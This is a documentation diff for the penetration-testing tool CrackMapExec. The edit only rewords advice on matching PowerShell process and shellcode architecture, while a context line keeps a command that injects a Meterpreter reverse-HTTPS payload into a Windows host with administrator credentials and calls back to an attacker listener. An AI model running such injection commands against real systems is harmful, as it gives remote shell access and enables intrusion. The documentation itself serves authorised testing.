@@ -5,8 +5,8 @@ CrackMapExec automates in-memory Meterpreter injection using PowerShell: in the 
 python crackmapexec.py 172.16.112.130 -u Administrator -p P@ssw0rd --inject met_reverse_https --met-options 172.16.112.1 9000
 ```
 #Dealing with System Architectures (Important! Please read!)
-CrackMapExec (or the underlying PowerSploit ```Invoke-Shellcode``` script for that matter) has no way of detecting if the architecture of the PowerShell process and payload you're injecting match.
-By default, on a x64 Windows system a x64 PowerShell process is created which will crash if you inject x32 shellcode and vice-versa. Unless you're injecting x64 shellcode, you should always use the ```--force-ps32``` flag when targeting a 64-bit OS to create a x32 PowerShell process.
+CrackMapExec (or the underlying PowerSploit script for that matter) has no way of detecting if the architecture of the PowerShell process and payload you're injecting match.
+By default, on a 64-bit Windows system a 64-bit PowerShell process is created which will crash if you inject 32-bit shellcode and vice-versa. Unless you're injecting 64-bit shellcode, you should always use the ```--force-ps32``` flag when targeting a 64-bit OS to create a 32-bit PowerShell process.
 
 Example:
 ```
